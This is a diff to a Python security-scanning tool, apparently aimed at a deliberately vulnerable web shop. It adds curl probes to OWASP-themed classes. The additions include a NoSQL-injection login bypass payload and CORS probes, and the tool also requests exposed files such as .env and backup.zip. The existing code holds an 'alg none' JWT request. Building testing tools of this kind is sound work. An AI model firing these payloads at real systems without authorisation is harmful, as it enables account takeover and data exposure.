@@ -524,6 +524,10 @@ class AutenticacionJWT(EspecialistaOWASP):
             _curl(f"{base}/api/Users",
                   "-H", f"Authorization: Bearer {_JWT_ALG_NONE}"),
             _curl(f"{base}/encryptionkeys/jwt.pub"),
+            _curl(f"{base}/rest/user/login", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", '{"email":{"$ne":null},'
+                        '"password":{"$ne":null}}'),
         ]
 
 
@@ -545,6 +549,10 @@ class ControlAccesoIDOR(EspecialistaOWASP):
             _curl(f"{base}/rest/basket/1"),
             _curl(f"{base}/api/Addresss/1"),
             _curl(f"{base}/rest/user/authentication-details"),
+            _curl(f"{base}/api/Users"),
+            _curl(f"{base}/api/Users", "-H",
+                  "Origin: https://optimus.invalid"),
+            _curl(f"{base}/api/Users", "-X", "OPTIONS"),
         ]
 
 
@@ -565,6 +573,9 @@ class ExposicionDatos(EspecialistaOWASP):
             _curl(f"{base}/.git/HEAD"),
             _curl(f"{base}/ftp"),
             _curl(f"{base}/metrics"),
+            _curl(f"{base}/api-docs"),
+            _curl(f"{base}/.env"),
+            _curl(f"{base}/backup.zip"),
             ["gobuster", "dir", "-u", f"{base}/",
              "-w", "/usr/share/optimus/wordlist.txt",
              "-t", "5", "--timeout", "10s", "-q", "--no-error"],
@@ -615,7 +626,8 @@ def acciones_recon_base(host: str,
         ["nikto", "-h", base, "-maxtime", "90s", "-timeout", "10",
          "-nointeractive"],
         _curl(f"{base}/", "-I"),
-    ]
+    ] + ([["testssl.sh", "--quiet", "--protocols", "--headers",
+           f"{host}:{puerto}"]] if puerto == 443 else [])
 
 
 # -- especialistas API REST/GraphQL (Fase 6.1) ------------------------------
